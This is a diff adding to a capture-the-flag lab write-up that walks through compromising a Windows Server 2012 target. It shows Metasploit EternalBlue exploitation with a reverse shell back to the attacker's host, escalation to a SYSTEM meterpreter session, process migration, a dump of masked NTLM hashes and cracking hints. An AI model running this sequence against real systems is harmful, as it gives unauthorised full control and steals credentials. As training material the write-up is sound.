@@ -198,18 +198,196 @@ C:\Windows\system32>
 ## Task 3: Escalate 
 
 #### Q: 
-A: 
+A: post/multi/manage/shell_to_meterpreter
 
 ```bash
-    msf > use windows/smb/ms17_010_eternalblue
-    msf exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 10.66.160.78
-    RHOSTS => 10.66.160.78
-    msf exploit(windows/smb/ms17_010_eternalblue) > set payload windows/x64/shell/reverse_tcp
-    payload => windows/x64/shell/reverse_tcp
-    msf exploit(windows/smb/ms17_010_eternalblue) > run
+msf > use windows/smb/ms17_010_eternalblue
+msf exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 10.66.132.2
+RHOSTS => 10.66.132.2
+msf exploit(windows/smb/ms17_010_eternalblue) > set payload windows/x64/shell/reverse_tcp
+payload => windows/x64/shell/reverse_tcp
+msf exploit(windows/smb/ms17_010_eternalblue) > run
+[*] Started reverse TCP handler on 10.66.115.71:4444 
+[*] 10.66.132.2:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 10.66.132.2:445       - Host is likely VULNERABLE to MS17-010! - Windows Server 2012 R2 Datacenter 9600 x64 (64-bit)
+[*] 10.66.132.2:445       - Scanned 1 of 1 hosts (100% complete)
+[+] 10.66.132.2:445 - The target is vulnerable.
+[*] 10.66.132.2:445 - shellcode size: 1283
+[*] 10.66.132.2:445 - numGroomConn: 12
+[*] 10.66.132.2:445 - Target OS: Windows Server 2012 R2 Datacenter 9600
+[+] 10.66.132.2:445 - got good NT Trans response
+[+] 10.66.132.2:445 - got good NT Trans response
+[+] 10.66.132.2:445 - SMB1 session setup allocate nonpaged pool success
+[+] 10.66.132.2:445 - SMB1 session setup allocate nonpaged pool success
+[+] 10.66.132.2:445 - good response status for nx: INVALID_PARAMETER
+[+] 10.66.132.2:445 - good response status for nx: INVALID_PARAMETER
+[*] Sending stage (336 bytes) to 10.66.132.2
+[*] Command shell session 2 opened (10.66.115.71:4444 -> 10.66.132.2:49230) at 2026-12-03 02:52:41 +0000
 
 
+Shell Banner:
+Microsoft Windows [Version 6.3.9600]
+-----
+          
+C:\Windows\system32>whoami
+whoami
+nt authority\system
 
+C:\Windows\system32>^Z
+Background session 2? [y/N]  y
 
+msf exploit(windows/smb/ms17_010_eternalblue) > sessions -l
 
+Active sessions
+===============
+
+  Id  Name  Type               Information                                 Connection
+  --  ----  ----               -----------                                 ----------
+  2         shell x64/windows  Shell Banner: Microsoft Windows [Version 6  10.66.115.71:4444 -> 10.66.132.2:49230 (10.
+                               .3.9600] -----                              66.132.2)
+
+msf exploit(windows/smb/ms17_010_eternalblue) > use post/multi/manage/shell_to_meterpreter
+msf post(multi/manage/shell_to_meterpreter) > show options
+#...
+msf post(multi/manage/shell_to_meterpreter) > set LHOST 10.66.115.71
+LHOST => 10.66.115.71
+msf post(multi/manage/shell_to_meterpreter) > set SESSION 2
+SESSION => 2
+msf post(multi/manage/shell_to_meterpreter) > run
+[*] Upgrading session ID: 2
+[*] Starting exploit/multi/handler
+[*] Started reverse TCP handler on 10.66.115.71:4433 
+[*] Post module execution completed
+msf post(multi/manage/shell_to_meterpreter) > 
+[*] Stopping exploit/multi/handler
+
+msf post(multi/manage/shell_to_meterpreter) > sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type               Information                                 Connection
+  --  ----  ----               -----------                                 ----------
+  2         shell x64/windows  Shell Banner: Microsoft Windows [Version 6  10.66.115.71:4444 -> 10.66.132.2:49230 (10.
+                               .3.9600] -----                              66.132.2)
+
+msf post(multi/manage/shell_to_meterpreter) > sessions -i 2
+#...
+msf post(multi/manage/shell_to_meterpreter) > show options 
+msf post(multi/manage/shell_to_meterpreter) > run
+[*] Upgrading session ID: 2
+[*] Starting exploit/multi/handler
+[*] Started reverse TCP handler on 10.66.115.71:4433 
+[*] Post module execution completed
+msf post(multi/manage/shell_to_meterpreter) > 
+[*] Sending stage (262332 bytes) to 10.66.132.2
+[*] Meterpreter session 3 opened (10.66.115.71:4433 -> 10.66.132.2:49347) at 2026-12-03 03:18:16 +0000
+[*] Stopping exploit/multi/handler
+
+msf post(multi/manage/shell_to_meterpreter) > sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                     Information                              Connection
+  --  ----  ----                     -----------                              ----------
+  2         shell x64/windows        Shell Banner: Microsoft Windows [Versio  10.66.115.71:4444 -> 10.66.132.2:49230 (
+                                     n 6.3.9600] -----                        10.66.132.2)
+  3         meterpreter x64/windows  NT AUTHORITY\SYSTEM @ WIN-JO6REVNMMMP    10.66.115.71:4433 -> 10.66.132.2:49347 (
+                                                                              10.66.132.2)
 ```
+
+Verify that we have escalated to NT AUTHORITY\SYSTEM. Run getsystem to confirm this. Feel free to open a dos shell via the command 'shell' and run 'whoami'. 
+```bash 
+msf post(multi/manage/shell_to_meterpreter) > sessions -i 3
+[*] Starting interaction with 3...
+
+meterpreter > ls 
+#...
+040777/rwxrwxrwx  4096      dir   2014-03-21 19:08:19 +0000  zh-TW
+100666/rw-rw-rw-  432640    fil   2014-03-21 18:50:01 +0000  zipfldr.dll
+
+meterpreter > shell
+Process 2700 created.
+Channel 1 created.
+Microsoft Windows [Version 6.3.9600]
+(c) 2013 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>whoami
+whoami
+nt authority\system
+
+C:\Windows\system32>
+C:\Windows\system32>^Z
+Background channel 1? [y/N]  y
+meterpreter > 
+```
+
+List all of the processes running via the 'ps' command. 
+
+```bash 
+meterpreter > ps
+
+Process List
+============
+
+ PID   PPID  Name                 Arch  Session  User                          Path
+ ---   ----  ----                 ----  -------  ----                          ----
+ 0     0     [System Process]
+ 4     0     System               x64   0
+ #...
+ 496   404   lsass.exe            x64   0        NT AUTHORITY\SYSTEM           C:\Windows\system32\lsass.exe
+ #...
+ 1628  2388  powershell.exe       x64   0        NT AUTHORITY\SYSTEM           C:\Windows\System32\WindowsPowerShell\v
+                                                                               1.0\powershell.exe
+ #...
+ 2600  588   cmd.exe              x64   0        NT AUTHORITY\SYSTEM           C:\Windows\System32\cmd.exe
+ 2700  1628  cmd.exe              x64   0        NT AUTHORITY\SYSTEM           C:\Windows\system32\cmd.exe
+
+meterpreter > 
+```
+Migrate to this process using the 'migrate PROCESS_ID' command where the process id is the one you just wrote down in the previous step. This may take several attempts, migrating processes is not very stable. If this fails, you may need to re-run the conversion process or reboot the machine and start once again. If this happens, try a different process next time. 
+
+```bash 
+meterpreter > migrate 1628
+[-] Process already running at PID 1628
+meterpreter > migrate 2600
+[*] Migrating from 1628 to 2600...
+[*] Migration completed successfully.
+meterpreter >
+```
+<br />
+
+
+## Task 4: Cracking  
+
+#### Q: Within our elevated meterpreter shell, run the command 'hashdump'. This will dump all of the passwords on the machine as long as we have the correct privileges to do so. What is the name of the non-default user? 
+A: Jon
+
+```bash 
+meterpreter > hashdump
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:f311****************************:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6****************************:::
+Jon:1002:aad3b435b51404eeaad3b435b51404ee:ffb4****************************:::
+meterpreter > 
+```
+
+#### Q: Copy this password hash to a file and research how to crack it. What is the cracked password?
+A: al******
+
+```bash 
+echo "ffb4****************************" > jon_hash.txt 
+#could also run: hashcat -m {NTLM} -a 0 {wordlist} jon_hash.txt
+#or john 
+```
+The rainbow table at CrackStation.net got Jon's pw hash returned in a few seconds: al******
+<br />
+
+
+
+
+## Task 5: Find flags! 
+
+#### Q: Flag1? This flag can be found at the system root. 
+A: Jon
+
